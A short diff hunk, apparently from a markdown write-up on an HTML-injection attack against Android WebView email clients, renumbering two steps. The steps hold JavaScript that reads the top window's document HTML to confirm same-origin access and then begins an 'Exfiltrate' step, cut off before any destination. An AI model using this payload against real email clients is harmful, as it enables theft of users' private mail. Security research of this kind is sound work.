@@ -29,14 +29,14 @@ Mobile email clients rendering HTML in Android WebView may block `<script>` tags
 -->
 ```
 
-4. **Confirm same-origin access:**
+1. **Confirm same-origin access:**
 
 ```javascript
 var parentHTML = window.top.document.body.innerHTML;
 alert(parentHTML.length);
 ```
 
-5. **Exfiltrate:**
+1. **Exfiltrate:**
 
 ```javascript
 var data = window.top.document.body.innerHTML;
